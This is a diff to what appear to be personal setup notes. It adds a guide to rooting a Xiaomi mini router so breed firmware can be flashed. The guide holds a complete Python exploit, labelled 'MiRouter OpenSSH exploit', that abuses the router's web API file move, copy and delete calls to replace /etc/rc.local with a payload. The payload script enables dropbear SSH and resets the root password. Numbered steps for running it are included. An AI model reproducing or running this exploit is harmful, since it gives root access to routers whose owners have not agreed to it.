@@ -22,3 +22,91 @@ service v2ray start|stop|status|reload|restart|force-reload
 localhost, 127.0.0.0/8, ::1
 
 ## re-config web server
+
+# xiaomi router mini flash breed   
+1, crack ssh  
+make file mini.py   
+<pre>#!/bin/python3
+import requests
+import time
+def main():
+    Session = input("Paste your session here: ")
+    #Session = '1387acc0547bc5188bc22bb811b2db9c'
+    print('++++++++++++++++++++++++++++++++++++++++++++++++++')
+    print('+          MiRouter OpenSSH exploit              +')
+    print('+    Codez by dadadazhiliao,QQ:271607603         +')
+    print('++++++++++++++++++++++++++++++++++++++++++++++++++')
+    print("Prepare hacking your MiRouter")
+    time.sleep(3)
+    upload(Session, 'payload', '/extdisks/sda1')
+    #print ('payload on the way.')
+    for i in range(1,10):
+        print('>'*i,'payload on the way',end='\r')
+        time.sleep(0.3)
+    filemv(Session, '/etc/rc.local', '/etc/rc.local.bak')
+    for i in range(11,15):
+        print('>'*i,'exploit it                ',end='\r')
+        time.sleep(0.3)
+    filecp(Session, '/extdisks/sda1/payload', '/etc/')
+    for i in range(16,20):
+        print('>'*i,'exploit it                ',end='\r')
+        time.sleep(0.3)
+    filemv(Session, '/etc/payload', '/etc/rc.local')
+    for i in range(21,25):
+        print('>'*i,'exploit it                ',end='\r')
+        time.sleep(0.3)
+    filerm(Session, '/extdisks/sda1/payload')
+    print('>'*26,'done                ')
+    print('Reboot your Router and get the ssh,enjoy :)')
+    #filerm(Session, '/userdisk/data/payload')
+def upload(Session,file,fpath):
+    MiUrl = 'http://192.168.31.1/upload?stok=' + Session + '&secret=' + Session + '&target=' + fpath + '&targetRootPath=/'
+    files = {'file': ('payload', open(file, 'rb'), 'application/octet-stream', {'Expires': '0'})}
+    req = requests.post(url = MiUrl, files = files)
+    #print (req.content)
+
+def filemv(Session,mfile,dist):
+    MiUrl = 'http://192.168.31.1/cgi-bin/luci/;stok=' + Session + '/api/xqdatacenter/request'
+    data = {"payload":'{"api":50,"source":"' + mfile + '","target":"' + dist + '","token":"' + Session +'"}'}
+    req = requests.post(MiUrl, data=data)
+    #print (req.content)
+
+def filecp(Session,mfile,distdir):
+    MiUrl = 'http://192.168.31.1/cgi-bin/luci/;stok=' + Session + '/api/xqdatacenter/request'
+    data = {"payload":'{"api":4,"source":"' + mfile + '","target":"' + distdir + '","token":"' + Session +'"}'}
+    req = requests.post(MiUrl, data=data)
+    #print (req.content)
+def filerm(Session,dfile):
+    MiUrl = 'http://192.168.31.1/cgi-bin/luci/;stok=' + Session + '/api/xqdatacenter/request'
+    data = {"payload":'{"api":2,"path":"' + dfile + '","token":"' + Session +'"}'}
+    req = requests.post(MiUrl, data=data)
+    #print (req.content)
+if __name__ == '__main__':
+    main()
+    exit()
+#End</pre>  
+then, `sudo chmod +x mini.py`  
+make file payload   
+<pre># restore phy config
+speed=$(uci -q get xiaoqiang.common.WAN_SPEED)
+[ -n "$speed" ] && /usr/sbin/phyhelper swan "$speed"
+sed -i ":x;N;s/if \[.*\; then\n.*return 0\n.*fi/#hehe/;b x" /etc/init.d/dropbear
+/etc/init.d/dropbear start
+pwd=password
+(echo $pwd; sleep 1; echo $pwd) | passwd root
+exit 0</pre>
+please use your _password_ instead of pwd=_password_    
+copy two files mini.py and payload to usb-disk
+
+2, flash xiaomi mini router   
+use firmware ver2.6.11 or ver2.7.11 into mini router, then recover to factory initial set     
+  
+3, insert usb-disk with two files(mini.py and payload) to xiaomi mini router 
+from `http://192.168.31.1/cgi-bin/luci/;stok=e00b01a819d8a18b93d6cedb6f74d621/......` get stok value like "e00b01a819d8a18b93d6cedb6f74d621" 
+then run mini.py in usb-disk`python3 mini.py`    
+wait...   
+...
+restart mini router, you can ssh xiaomi mini router    
+   
+4    
+
